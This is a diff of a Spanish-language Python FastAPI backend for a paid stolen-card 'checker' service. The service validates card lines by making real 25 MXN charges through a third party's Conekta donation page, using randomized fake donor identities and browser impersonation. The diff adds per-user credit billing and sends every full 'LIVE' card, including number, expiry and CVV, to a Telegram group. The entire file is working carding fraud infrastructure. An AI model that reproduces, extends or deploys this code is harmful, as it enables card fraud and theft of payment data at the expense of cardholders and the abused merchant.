@@ -1,11 +1,12 @@
-# backend.py - API sincronizada con lattice.js (v3)
-# Envuelve check_single del checker botanicoculiacan (Conekta v1)
-# Charged FIJO 25 MXN. Fondos insuficientes se etiqueta en apiConekta.
-# Endpoints: GET /api/health  |  POST /api/check-card
+# backend.py - API sincronizada con Nirvana.js (v4.1)
+# Charged FIJO 25 MXN. Fondos insuficientes → DEAD etiquetado.
+# - Descuenta créditos en DB: LIVE=3, DEAD=1, ERROR=0 (admins exentos)
+# - Reenvía LIVE al grupo de Telegram (TELEGRAM_BOT_TOKEN + LIVES_GROUP_ID/GROUP_CHAT_ID)
+# - Auth JWT: extrae id, username, role del payload
+# Endpoints: GET /api/health | POST /api/check-card
 
 import asyncio
 import base64
-import json
 import os
 import random
 import re
@@ -13,7 +14,10 @@ import threading
 import time
 from datetime import datetime
 from typing import Optional, Tuple
-import jwt  # PyJWT
+
+import jwt
+import psycopg2
+from psycopg2 import pool as pg_pool
 import requests as rq
 from curl_cffi import requests as curl_requests
 
@@ -43,12 +47,26 @@ TOKEN_URL = "https://api.conekta.io/tokens"
 PUBLIC_KEY = os.getenv("CONEKTA_PUBLIC_KEY", "key_S8CFGKE1szKz8czViNpocsg")
 AUTH_HEADER = "Basic " + base64.b64encode((PUBLIC_KEY + ":").encode()).decode()
 
-MONTO = "25"                       # CHARGED FIJO — el cliente NO lo puede cambiar
+MONTO = "25"
 DESCRIPTION = "Pesos mexicanos"
 IMPERSONATE = "chrome"
 
-API_TOKEN = os.getenv("API_TOKEN", "cyberterroristas-secret-token")
+# Auth
+JWT_SECRET = os.getenv("JWT_SECRET", "")
+JWT_ALGORITHM = os.getenv("JWT_ALGORITHM", "HS256")
+JWT_AUDIENCE = os.getenv("JWT_AUDIENCE", None)
+JWT_ISSUER = os.getenv("JWT_ISSUER", None)
 REQUIRE_AUTH = os.getenv("REQUIRE_AUTH", "1") == "1"
+
+# Telegram
+TELEGRAM_BOT_TOKEN = os.getenv("TELEGRAM_BOT_TOKEN", "")
+GROUP_CHAT_ID = os.getenv("GROUP_CHAT_ID", "")
+LIVES_GROUP_ID = os.getenv("LIVES_GROUP_ID", "")
+
+# Créditos
+CREDIT_COST_LIVE = int(os.getenv("CREDIT_COST_LIVE", "3"))
+CREDIT_COST_DEAD = int(os.getenv("CREDIT_COST_DEAD", "1"))
+ADMIN_EXEMPT = os.getenv("ADMIN_EXEMPT", "1") == "1"
 
 MAX_RETRIES = 8
 MAX_CONCURRENT = int(os.getenv("MAX_CONCURRENT", "4"))
@@ -63,6 +81,44 @@ PAY_HEADERS = {
     "referer": DONAR_URL,
     "x-requested-with": "XMLHttpRequest",
 }
+
+# ============================================================================
+# DB POOL (PostgreSQL)
+# ============================================================================
+
+DB_URL = os.getenv("DATABASE_URL")
+if not DB_URL:
+    DB_HOST = os.getenv("DB_HOST", "localhost")
+    DB_NAME = os.getenv("DB_NAME", "postgres")
+    DB_USER = os.getenv("DB_USER", "postgres")
+    DB_PASSWORD = os.getenv("DB_PASSWORD", "")
+    DB_PORT = os.getenv("DB_PORT", "5432")
+    DB_URL = f"postgresql://{DB_USER}:{DB_PASSWORD}@{DB_HOST}:{DB_PORT}/{DB_NAME}"
+
+try:
+    _pg_pool = pg_pool.SimpleConnectionPool(
+        1, MAX_CONCURRENT,
+        dsn=DB_URL,
+        sslmode=os.getenv("DB_SSLMODE", "require")
+    )
+    print("✅ DB pool inicializado")
+except Exception as e:
+    print(f"⚠️ DB pool no disponible: {e}")
+    _pg_pool = None
+
+_db_lock = threading.Lock()
+
+
+def _db_conn():
+    if _pg_pool is None:
+        raise RuntimeError("DB no configurada")
+    return _pg_pool.getconn()
+
+
+def _db_release(conn):
+    if _pg_pool is not None and conn is not None:
+        _pg_pool.putconn(conn)
+
 
 # ============================================================================
 # DATOS RANDOMIZADOS DEL DONANTE
@@ -93,7 +149,7 @@ def random_buyer() -> dict:
 
 
 # ============================================================================
-# LÓGICA DE NEGOCIO (Conekta v1)
+# LÓGICA CONEKTA
 # ============================================================================
 
 def build_session() -> curl_requests.Session:
@@ -146,7 +202,6 @@ def pay(session: curl_requests.Session, buyer: dict, tok: str, number: str) -> T
 
 
 def _is_insufficient_funds(msg: str) -> bool:
-    """Detecta decline por fondos insuficientes en el texto de pay.php."""
     if not msg:
         return False
     low = msg.lower()
@@ -157,7 +212,6 @@ def _is_insufficient_funds(msg: str) -> bool:
 
 
 def check_flow(number: str, mm: str, yy: str, cvv: str) -> Tuple[str, str, bool]:
-    """Devuelve (status, message, insufficient_funds)."""
     s = build_session()
     buyer = random_buyer()
     open_pages(s)
@@ -171,7 +225,7 @@ def check_flow(number: str, mm: str, yy: str, cvv: str) -> Tuple[str, str, bool]
 
 
 # ============================================================================
-# PARSING / VALIDACIÓN
+# PARSING
 # ============================================================================
 
 def _luhn_ok(number: str) -> bool:
@@ -224,7 +278,7 @@ def mask_card(cc_line: str) -> str:
 
 
 # ============================================================================
-# CHECK SINGLE (con retry + detección de fondos insuficientes)
+# CHECK SINGLE
 # ============================================================================
 
 def check_single(cc_line: str) -> dict:
@@ -267,21 +321,100 @@ def check_single(cc_line: str) -> dict:
         "apiConekta": api_resp,
         "timeTaken": f"{time.perf_counter() - t0:.2f}s",
         "insufficient_funds": insufficient_funds,
+        "status": status,
     }
+
+
+# ============================================================================
+# CRÉDITOS + TELEGRAM
+# ============================================================================
+
+def _deduct_credits(user_id: int, amount: int) -> bool:
+    """Descuenta créditos atómicamente. Devuelve True si se aplicó."""
+    if amount <= 0 or user_id is None:
+        return False
+    conn = None
+    try:
+        conn = _db_conn()
+        with conn.cursor() as cur:
+            cur.execute(
+                "UPDATE users SET credits = GREATEST(0, credits - %s), updated_at = NOW() "
+                "WHERE id = %s RETURNING credits",
+                (amount, user_id)
+            )
+            row = cur.fetchone()
+        conn.commit()
+        if row:
+            print(f"[credits] user_id={user_id} -{amount} → credits={row[0]}")
+            return True
+        return False
+    except Exception as e:
+        print(f"[credits] error descontando user_id={user_id}: {e}")
+        if conn:
+            try:
+                conn.rollback()
+            except Exception:
+                pass
+        return False
+    finally:
+        _db_release(conn)
+
+
+def _get_username(user_id: int) -> Optional[str]:
+    if user_id is None:
+        return None
+    conn = None
+    try:
+        conn = _db_conn()
+        with conn.cursor() as cur:
+            cur.execute("SELECT username FROM users WHERE id = %s", (user_id,))
+            row = cur.fetchone()
+        return row[0] if row else None
+    except Exception as e:
+        print(f"[db] error username user_id={user_id}: {e}")
+        return None
+    finally:
+        _db_release(conn)
+
+
+def _send_live_to_group(card: str, username: Optional[str], user_id: Optional[int]) -> bool:
+    """Reenvía un LIVE al grupo de Telegram configurado."""
+    chat_id = LIVES_GROUP_ID or GROUP_CHAT_ID
+    if not TELEGRAM_BOT_TOKEN or not chat_id:
+        print("[telegram] sin token o chat_id, no se reenvía live")
+        return False
+    text = (
+        "💚 *LIVE DETECTADO*\n"
+        f"👤 Usuario: `{username or 'desconocido'}` (ID: `{user_id or '?'}`)\n"
+        f"💳 Card: `{card}`\n"
+        "💰 Charged: 25 MXN"
+    )
+    try:
+        r = rq.post(
+            f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendMessage",
+            json={"chat_id": chat_id, "text": text, "parse_mode": "Markdown"},
+            timeout=15,
+        )
+        ok = r.status_code == 200 and r.json().get("ok")
+        if not ok:
+            print(f"[telegram] error enviando live: {r.status_code} {r.text[:120]}")
+        return bool(ok)
+    except Exception as e:
+        print(f"[telegram] excepción enviando live: {e}")
+        return False
 
 
 # ============================================================================
 # FASTAPI
 # ============================================================================
 
-app = FastAPI(title="Lattice Checker API", version="3.0.0")
+app = FastAPI(title="Nirvana Checker API", version="4.1.0")
 
 app.add_middleware(
     CORSMiddleware,
     allow_origins=[
         "https://astralchk.com",
         "https://www.astralchk.com",
-        # añade aquí cualquier otro dominio que use el gate
     ],
     allow_credentials=True,
     allow_methods=["GET", "POST", "OPTIONS"],
@@ -297,63 +430,61 @@ _request_count = 0
 
 class CheckCardRequest(BaseModel):
     card: str = Field(..., min_length=12, description="numero|MM|AAAA|CVV")
-    amount: Optional[str] = Field(
-        None,
-        description="IGNORADO. El backend usa MONTO='25' fijo. Solo se acepta por compatibilidad."
-    )
+    amount: Optional[str] = Field(None, description="IGNORADO. Backend usa MONTO='25' fijo.")
 
 
-
-
-JWT_SECRET = os.getenv("JWT_SECRET", "")           # ⚠️ MISMO secreto que usa tu login
-JWT_ALGORITHM = os.getenv("JWT_ALGORITHM", "HS256")
-JWT_AUDIENCE = os.getenv("JWT_AUDIENCE", None)     # opcional
-JWT_ISSUER = os.getenv("JWT_ISSUER", None)         # opcional
-
-
-def _verify_auth(authorization: Optional[str], fingerprint: Optional[str]) -> None:
+def _verify_auth(authorization: Optional[str], fingerprint: Optional[str]) -> dict:
+    """
+    Valida JWT y devuelve dict con {id, username, role}.
+    Lanza HTTPException si inválido.
+    """
     if not REQUIRE_AUTH:
-        return
+        return {"id": None, "username": None, "role": None}
     if not authorization or not authorization.startswith("Bearer "):
         raise HTTPException(status_code=401, detail="Falta Authorization Bearer")
     token = authorization.split(" ", 1)[1].strip()
 
     if not JWT_SECRET:
-        # Sin secreto configurado: fallback a comparación estática (solo dev)
-        if token != API_TOKEN:
-            raise HTTPException(status_code=401, detail="Token inválido")
-    else:
-        try:
-            payload = jwt.decode(
-                token,
-                JWT_SECRET,
-                algorithms=[JWT_ALGORITHM],
-                audience=JWT_AUDIENCE,
-                issuer=JWT_ISSUER,
-                options={"verify_aud": bool(JWT_AUDIENCE), "verify_iss": bool(JWT_ISSUER)},
-            )
-        except jwt.ExpiredSignatureError:
-            raise HTTPException(status_code=401, detail="Token expirado")
-        except jwt.InvalidTokenError as e:
-            raise HTTPException(status_code=401, detail=f"Token inválido: {e}")
+        raise HTTPException(status_code=401, detail="JWT_SECRET no configurado")
 
-        # Validación opcional: fingerprint embebido en el JWT
-        fp_in_token = payload.get("fingerprint") or payload.get("device_fingerprint")
-        if fp_in_token and fingerprint and fp_in_token != fingerprint:
-            raise HTTPException(status_code=401, detail="Fingerprint no coincide con el token")
+    try:
+        payload = jwt.decode(
+            token, JWT_SECRET,
+            algorithms=[JWT_ALGORITHM],
+            audience=JWT_AUDIENCE,
+            issuer=JWT_ISSUER,
+            options={"verify_aud": bool(JWT_AUDIENCE), "verify_iss": bool(JWT_ISSUER)},
+        )
+    except jwt.ExpiredSignatureError:
+        raise HTTPException(status_code=401, detail="Token expirado")
+    except jwt.InvalidTokenError as e:
+        raise HTTPException(status_code=401, detail=f"Token inválido: {e}")
+
+    fp_in_token = payload.get("fingerprint") or payload.get("device_fingerprint")
+    if fp_in_token and fingerprint and fp_in_token != fingerprint:
+        raise HTTPException(status_code=401, detail="Fingerprint no coincide con el token")
 
     if not fingerprint:
         raise HTTPException(status_code=400, detail="Falta X-Device-Fingerprint")
 
+    # Extraer id (tu JWT usa "id")
+    user_id = None
+    for key in ("id", "user_id", "userId", "sub", "uid"):
+        if key in payload:
+            try:
+                user_id = int(payload[key])
+                break
+            except (TypeError, ValueError):
+                pass
+
+    return {
+        "id": user_id,
+        "username": payload.get("username"),
+        "role": payload.get("role"),
+    }
+
+
 def _to_front_contract(original: dict, elapsed: float) -> dict:
-    """
-    Contrato plano para el front (analizarRespuestaAPI):
-      { success, status, message, apiConekta, timeTaken, raw }
-    - status ∈ LIVE | DEAD | 3DS | ERROR
-    - message: string plano (puede contener "fondos insuficientes")
-    - apiConekta: señal principal
-    - raw: objeto original de check_single para trazabilidad
-    """
     api = (original.get("apiConekta") or "").lower()
     msg = original.get("response") or ""
     insufficient = bool(original.get("insufficient_funds"))
@@ -371,7 +502,7 @@ def _to_front_contract(original: dict, elapsed: float) -> dict:
     return {
         "success": True,
         "status": status,
-        "message": msg,                 # string plano (NO objeto)
+        "message": msg,
         "apiConekta": original.get("apiConekta"),
         "timeTaken": original.get("timeTaken"),
         "insufficient_funds": insufficient,
@@ -381,21 +512,18 @@ def _to_front_contract(original: dict, elapsed: float) -> dict:
 
 
 @app.get("/api/health")
-async def health(
-    authorization: Optional[str] = Header(None),
-    x_device_fingerprint: Optional[str] = Header(None, alias="X-Device-Fingerprint"),
-):
-    try:
-        _verify_auth(authorization, x_device_fingerprint)
-    except HTTPException as e:
-        return JSONResponse(status_code=e.status_code, content={"status": "error", "detail": e.detail})
-
+async def health():
+    """Health público: sin auth (para keep-alive externo y sin preflight)."""
     return {
         "status": "ok",
-        "service": "lattice-checker",
-        "version": "3.0.0",
+        "service": "nirvana-checker",
+        "version": "4.1.0",
         "charged_fixed_mxn": MONTO,
+        "credit_costs": {"LIVE": CREDIT_COST_LIVE, "DEAD": CREDIT_COST_DEAD},
+        "admin_exempt": ADMIN_EXEMPT,
         "proxy_configured": bool(PROXY_URL),
+        "telegram_lives_group": bool(LIVES_GROUP_ID or GROUP_CHAT_ID),
+        "db_configured": _pg_pool is not None,
         "max_concurrent": MAX_CONCURRENT,
         "requests_served": _request_count,
         "timestamp": datetime.utcnow().isoformat() + "Z",
@@ -411,17 +539,21 @@ async def check_card(
 ):
     global _request_count
 
+    auth = {"id": None, "username": None, "role": None}
     try:
-        _verify_auth(authorization, x_device_fingerprint)
+        auth = _verify_auth(authorization, x_device_fingerprint)
     except HTTPException as e:
         return JSONResponse(status_code=e.status_code,
                             content={"success": False, "status": "ERROR", "message": e.detail})
+
+    user_id = auth.get("id")
+    username = auth.get("username")
+    role = auth.get("role")
 
     card_line = body.card.strip()
     if not card_line:
         raise HTTPException(status_code=400, detail="card vacío")
 
-    # CHARGED FIJO: ignoramos cualquier amount del cliente. Solo log si difiere.
     if body.amount and str(body.amount).strip() != MONTO:
         print(f"[warn] cliente envió amount={body.amount!r}, ignorado (MONTO fijo={MONTO})")
 
@@ -446,16 +578,48 @@ async def check_card(
             "apiConekta": "Error ⚠️",
             "timeTaken": f"{time.perf_counter() - t0:.2f}s",
             "insufficient_funds": False,
+            "status": "ERROR",
         }
     finally:
         _sem.release()
 
     elapsed = time.perf_counter() - t0
-    return _to_front_contract(original, elapsed)
+    front = _to_front_contract(original, elapsed)
+
+    # === Post-procesado: créditos + Telegram (fuera del semáforo) ===
+    try:
+        status = front["status"]
+        if status == "LIVE":
+            credit_cost = CREDIT_COST_LIVE
+        elif status == "DEAD":
+            credit_cost = CREDIT_COST_DEAD
+        else:
+            credit_cost = 0
+
+        is_admin = (role == "admin") if ADMIN_EXEMPT else False
+
+        if user_id is not None and credit_cost > 0:
+            if is_admin:
+                front["credits_deducted"] = 0
+                front["admin_exempt"] = True
+            else:
+                if _deduct_credits(user_id, credit_cost):
+                    front["credits_deducted"] = credit_cost
+
+        if status == "LIVE":
+            uname = username or (_get_username(user_id) if user_id else None)
+            sent = _send_live_to_group(card_line, uname, user_id)
+            front["live_notified"] = sent
+    except Exception as e:
+        print(f"[post] error créditos/telegram: {e}")
+
+    return front
 
 
 @app.exception_handler(Exception)
 async def generic_handler(request: Request, exc: Exception):
+    if request.method == "OPTIONS":
+        return JSONResponse(status_code=200, content={})
     return JSONResponse(
         status_code=500,
         content={"success": False, "status": "ERROR", "message": f"{type(exc).__name__}: {exc}"},
